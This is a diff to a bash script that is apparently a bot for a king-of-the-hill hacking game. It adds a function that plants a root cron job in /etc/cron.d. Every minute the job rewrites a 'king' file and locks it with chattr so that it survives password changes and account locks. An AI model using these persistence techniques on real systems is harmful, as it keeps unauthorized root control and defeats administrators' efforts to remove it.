@@ -47,6 +47,18 @@ watch_new_users() {
   fi
 }
 
+plant_cron_d() {
+  # System-wide cron entry — runs as root every minute regardless of whether
+  # sentry is connected. Survives password changes and account locks.
+  # Player must: rm /etc/cron.d/sentry-king (requires root)
+  [[ -f /etc/cron.d/sentry-king ]] && return
+  printf '* * * * * root /usr/bin/chattr -i %s 2>/dev/null; /bin/echo %s > %s; /usr/bin/chattr +i %s 2>/dev/null\n' \
+    "$KING_FILE" "$MYNAME" "$KING_FILE" "$KING_FILE" \
+    | sudo /usr/bin/tee /etc/cron.d/sentry-king > /dev/null 2>&1 || true
+  sudo /usr/bin/chmod 644 /etc/cron.d/sentry-king 2>/dev/null || true
+  slog "planted /etc/cron.d/sentry-king"
+}
+
 keep_tmux_alive() {
   tmux has-session -t "sentry-watch" 2>/dev/null && return
   tmux new-session -d -s "sentry-watch" -x 220 -y 50 2>/dev/null || true
@@ -67,6 +79,7 @@ patrol_loop() {
     (( cycle++ ))
     reclaim_king
     keep_tmux_alive
+    plant_cron_d
     (( cycle % 3 == 0 )) && sweep_suid_backdoors
     (( cycle % 5 == 0 )) && watch_new_users
     (( cycle % 8 == 0 )) && schedule_at_backup
@@ -77,6 +90,7 @@ patrol_loop() {
 # ── Main ─────────────────────────────────────────────────────────────────────
 reclaim_king
 keep_tmux_alive
+plant_cron_d
 schedule_at_backup
 slog "sentry started"
 
